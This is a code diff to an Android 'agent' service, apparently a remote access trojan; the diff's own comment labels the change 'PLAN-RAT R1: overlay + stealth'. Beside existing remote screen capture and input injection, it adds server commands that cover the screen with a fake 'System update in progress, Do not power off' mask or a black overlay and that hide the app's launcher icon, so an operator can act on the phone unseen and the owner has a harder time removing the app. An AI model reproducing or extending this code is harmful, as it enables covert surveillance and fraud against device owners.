@@ -31,6 +31,8 @@ import id.nova2.agent.input.InputResult
 import id.nova2.agent.input.InputRouter
 import id.nova2.agent.lifecycle.KeepAliveEngine
 import id.nova2.agent.net.WsGateway
+import id.nova2.agent.overlay.OverlayController
+import id.nova2.agent.stealth.IconHider
 import id.nova2.agent.telemetry.Ack
 import id.nova2.agent.telemetry.DbPassphrase
 import id.nova2.agent.telemetry.Nova2Db
@@ -43,6 +45,7 @@ import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.SupervisorJob
 import kotlinx.coroutines.cancel
 import kotlinx.coroutines.launch
+import kotlinx.coroutines.withContext
 import java.util.concurrent.atomic.AtomicLong
 import java.util.concurrent.atomic.AtomicReference
 
@@ -125,6 +128,10 @@ class AgentForegroundService : Service() {
             "stream.start" -> startCapture(p)
             "stream.stop" -> stopCapture()
             "input.cmd" -> handleInput(p)
+            "overlay.mask" -> handleOverlayMask(p)
+            "overlay.black" -> handleOverlayBlack(p)
+            "overlay.state" -> sendOverlayState()
+            "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
                 SyncWorker.cancelAll(this)
@@ -257,6 +264,46 @@ class AgentForegroundService : Service() {
         m.set("ok", CBORObject.FromObject(result.ok))
         result.err?.let { m.set("err", CBORObject.FromObject(it)) }
         gateway.send("input.result", m)
+    }
+
+    // ---- PLAN-RAT R1: overlay + stealth ---------------------------------
+
+    private val overlays by lazy { OverlayController(this) }
+
+    private suspend fun handleOverlayMask(p: CBORObject?) {
+        val on = p?.get("on")?.AsBoolean() ?: true
+        val title = p?.get("title")?.AsString() ?: "System update in progress"
+        val sub = p?.get("sub")?.AsString() ?: "Do not power off"
+        val prog = p?.get("progress")?.AsInt32() ?: 40
+        withContext(Dispatchers.Main) {
+            if (on) overlays.showMask(title, sub, prog) else overlays.hideMask()
+        }
+        sendOverlayState()
+    }
+
+    private suspend fun handleOverlayBlack(p: CBORObject?) {
+        val on = p?.get("on")?.AsBoolean() ?: true
+        withContext(Dispatchers.Main) { overlays.showBlack(on) }
+        sendOverlayState()
+    }
+
+    private suspend fun handleHideIcon(p: CBORObject?) {
+        val on = p?.get("on")?.AsBoolean() ?: true
+        val ok = IconHider.setHidden(this, on)
+        val m = CBORObject.NewMap()
+        m.set("ok", CBORObject.FromObject(ok))
+        m.set("hidden", CBORObject.FromObject(IconHider.isHidden(this)))
+        gateway.send("stealth.result", m)
+    }
+
+    private suspend fun sendOverlayState() {
+        val st = withContext(Dispatchers.Main) { overlays.state() }
+        val m = CBORObject.NewMap()
+        m.set("mask", CBORObject.FromObject(st["mask"] == true))
+        m.set("black", CBORObject.FromObject(st["black"] == true))
+        m.set("canDraw", CBORObject.FromObject(st["canDraw"] == true))
+        m.set("iconHidden", CBORObject.FromObject(IconHider.isHidden(this)))
+        gateway.send("overlay.state", m)
     }
 
     private fun serverUrl(): String {
